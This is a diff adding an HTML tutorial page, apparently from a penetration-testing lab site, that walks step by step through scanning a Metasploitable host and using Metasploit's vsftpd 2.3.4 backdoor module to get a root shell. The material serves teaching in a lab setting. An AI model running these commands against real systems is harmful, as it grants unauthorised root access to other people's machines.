@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>File Transfer Protocol</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+      body { font-family: 'Inter', sans-serif; }
+      pre { background-color: #f1f5f9; padding: 1rem; border-radius: 0.5rem; overflow-x: auto; }
+      code { font-family: monospace; }
+    </style>
+</head>
+<body class="bg-gray-100 text-gray-800 p-8">
+    <div class="max-w-4xl mx-auto bg-white rounded-lg shadow-xl p-8">
+        <a href="/" class="text-blue-600 hover:underline mb-6 block">&larr; Go Back</a>
+        <div class="markdown-content">
+            <h1>File Transfer Protocol</h1>
+            <p>Metasploit offers several ways to interact with and exploit <strong>FTP</strong> (File Transfer Protocol) services. The process typically involves reconnaissance to find vulnerabilities, followed by using a specific Metasploit module to gain access.</p>
+            <ol class="list-decimal list-inside pl-4 space-y-4">
+                <li>
+                    <p>Find the FTP version</p>
+                    <pre><code class="language-bash">root@attacker:~# nmap -sV -p 21 {{ metasploitable_ip }}</code></pre>
+                    <p>ussualy it should have <code>vsftpd 2.3.4</code> as ftp service</p>
+                </li>
+                <li>
+                    <p>Use <code>msfconsole</code> to open metaploit-framework console</p>
+                    <pre><code class="language-bash">root@attacker:~# msfconsole</code></pre>
+                    <pre><code class="language-bash">msf > </code></pre>
+                </li>
+                <li>
+                    <p>Search for the based on the ftp version.</p>
+                    <pre><code class="language-bash">msf > search vsftpd 2.3.4</code></pre>
+                    <p>normally we will have <code>exploit/unix/ftp/vsftpd_234_backdoor</code> as the expoit that we will use and based on the number of the search we can use it normally this is the first that we can use.</p>
+                </li>
+                <li>
+                    <p>then we can use the exploit</p>
+                    <pre><code class="language-bash">msf > use 0</code></pre>
+                </li>
+                <li>
+                    <p>then you can check on how to use the exploit</p>
+                    <pre><code class="language-bash">msf exploit(unix/ftp/vsftpd_234_backdoor) > show options</code></pre>
+                    <p>you can now <code>show options</code> and we can use the variables that is required for this exploit.</p>
+                </li>
+                <li>
+                    <p>set the remote hosts</p>
+                    <pre><code class="language-bash">msf exploit(unix/ftp/vsftpd_234_backdoor) > set RHOST {{ metasploitable_ip }}</code></pre>
+                </li>
+                <li>
+                    <p>then we can run the exploit.</p>
+                    <pre><code class="language-bash">msf exploit(unix/ftp/vsftpd_234_backdoor) > run</code></pre>
+                </li>
+                <li>
+                    <p>Next it will connect as root try different commands such as <code>ifconfig</code>, <code>hostname</code> to check if you are in the metasploitable.</p>
+                </li>
+            </ol>
+        </div>
+    </div>
+</body>
+</html>
+
